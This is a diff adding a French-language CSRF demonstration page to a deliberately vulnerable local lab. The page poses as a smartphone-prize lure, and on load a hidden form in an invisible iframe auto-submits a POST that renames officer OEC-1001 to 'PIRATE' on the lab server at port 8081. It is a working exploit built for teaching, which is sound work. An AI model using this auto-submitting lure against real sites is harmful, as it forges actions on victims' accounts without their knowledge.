@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<!--
+  Démonstration CSRF (V5) — page « piégée » d'un site tiers.
+  À ouvrir depuis un AUTRE serveur local, par exemple :
+    php -S 127.0.0.1:8082 -t labo_vulnerable
+    puis http://127.0.0.1:8082/attaque_csrf.html
+  Dès l'ouverture, le formulaire caché modifie l'officier OEC-1001 dans le labo (port 8081),
+  sans que la victime ait cliqué sur quoi que ce soit.
+-->
+<html lang="fr">
+<head><meta charset="utf-8"><title>Gagnez un smartphone !</title></head>
+<body style="font-family: sans-serif; text-align: center; padding: 60px;">
+  <h1>Félicitations, vous avez gagné !</h1>
+  <p>Chargement de votre cadeau…</p>
+  <iframe name="cache" style="display:none"></iframe>
+  <form id="f" action="http://127.0.0.1:8081/officier.php" method="post" target="cache">
+    <input type="hidden" name="matricule" value="OEC-1001">
+    <input type="hidden" name="nom" value="PIRATE">
+  </form>
+  <script>document.getElementById('f').submit();</script>
+</body>
+</html>
